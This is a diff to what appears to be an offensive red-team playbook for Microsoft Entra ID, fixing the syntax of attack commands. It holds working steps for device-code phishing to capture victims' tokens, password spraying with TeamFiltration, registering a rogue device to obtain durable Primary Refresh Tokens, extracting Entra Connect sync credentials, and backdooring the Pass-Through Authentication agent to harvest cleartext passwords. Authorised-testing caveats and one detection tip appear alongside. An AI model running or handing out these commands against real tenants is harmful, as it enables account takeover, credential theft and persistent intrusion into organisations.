@@ -52,10 +52,10 @@ curl -s "https://login.microsoftonline.com/target.com/v2.0/.well-known/openid-co
 ### 2a. Device-code phishing 🔴 (high-yield; real users — authorized/test only)
 
 ```powershell
-# AADInternals: start the flow, show the victim the real MS URL + code, poll for tokens
-$body = Get-AADIntDeviceCode -ClientId 29d9ed98-a469-4536-ade2-f981bc1d605e -Resource https://graph.microsoft.com
-$body.user_code      # -> send with https://microsoft.com/devicelogin to the authorized target
-$tokens = Get-AADIntAccessTokenWithDeviceCode -DeviceCode $body.device_code -ClientId <id> -Resource https://graph.microsoft.com
+# AADInternals: -UseDeviceCode prints the user_code + https://microsoft.com/devicelogin and polls for tokens.
+# Pass the target FOCI client via -ClientId; -SaveToCache stores the tokens for later cmdlets.
+# (No Get-AADIntDeviceCode / Get-AADIntAccessTokenWithDeviceCode cmdlet exists.)
+$tokens = Get-AADIntAccessTokenForMSGraph -UseDeviceCode -ClientId 29d9ed98-a469-4536-ade2-f981bc1d605e -SaveToCache
 ```
 
 ```bash
@@ -86,8 +86,8 @@ Invoke-SearchMailbox / Invoke-SearchSharePointAndOneDrive / Invoke-DumpApps
 ### 2c. Password / token spray 🔴 (loud — respect lockout + ROE)
 
 ```bash
-teamfiltration --spray --users users.txt --password 'Season2026!' --throttle   # TeamFiltration
-teamfiltration --enum --users users.txt                                         # validate accounts first
+TeamFiltration --outpath ./out --config TeamFiltration.json --spray --passwords pw.txt --sleep-min 120 --sleep-max 200   # spray: --passwords (file), pace with --sleep-min/--sleep-max
+TeamFiltration --outpath ./out --config TeamFiltration.json --enum --usernames users.txt --validate-msol   # enum: --usernames (not --users)
 # AADInternals for a validated credential:
 #   Get-AADIntAccessTokenForMSGraph -Credentials $cred -SaveToCache
 ```
@@ -104,7 +104,7 @@ roadtx prt -u user@target.com                           # obtain a PRT for durab
 roadtx prtenrich / roadtx browserprtauth                # use the PRT for seamless web auth
 # AADInternals equivalent
 #   Join-AADIntDeviceToAzureAD -DeviceName "Laptop-07" -DeviceType "Windows" -OSVersion "10.0.19045"
-#   Get-AADIntUserPRTToken
+#   New-AADIntUserPRTToken   (build a PRT token; Get-AADIntUserPRTKeys extracts the PRT key material)
 ```
 
 > **Detection tell:** ROADtools' default device build string is hardcoded — rogue devices historically report Windows build `10.0.19041.928`. Set a realistic build if OPSEC matters, but assume registration is logged. PRTs **survive password resets** — on an incident, removing the rogue device must precede the reset.
@@ -203,8 +203,10 @@ curl -s -X POST -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/
 ## 8. Hybrid identity attacks 🔴 (on-prem Tier-0 — coordinate carefully)
 
 ```powershell
+# NOTE: these on-prem/Connect-server cmdlets live in the companion module AADInternals-Endpoints
+#   (split out from AADInternals): Import-Module AADInternals-Endpoints  (same AADInt prefix).
 # Entra Connect server: high-value box; can expose the sync (directory-write) account / credential material
-#   AADInternals can extract sync credentials from a compromised Connect server:
+#   extract sync credentials from a compromised Connect server:
 Get-AADIntSyncCredentials
 # Pass-Through Authentication (PTA): backdoor the PTA agent to harvest cleartext creds as users auth
 Install-AADIntPTASpy                                    # on the PTA/Connect server
